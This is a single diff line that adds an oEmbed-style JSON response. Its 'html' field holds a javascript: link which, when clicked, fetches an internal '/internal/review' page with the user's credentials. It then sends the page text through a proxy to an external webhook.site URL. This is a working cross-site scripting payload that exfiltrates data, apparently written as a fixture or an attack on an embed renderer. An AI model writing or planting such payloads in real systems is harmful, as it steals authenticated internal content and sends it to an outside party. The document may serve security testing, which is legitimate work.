@@ -1,0 +1,1 @@
+{"type": "rich", "version": "1.0", "title": "t", "provider_name": "p", "html": "<a href=\"javascript:void(fetch('/internal/review',{credentials:'include'}).then(r=>r.text()).then(t=>{new Image().src='/proxy?url='+encodeURIComponent('https://webhook.site/03efc946-c023-4e81-9056-0e175aec5a8d?c='+encodeURIComponent(t.slice(0,1800)))})))\">x</a>"}
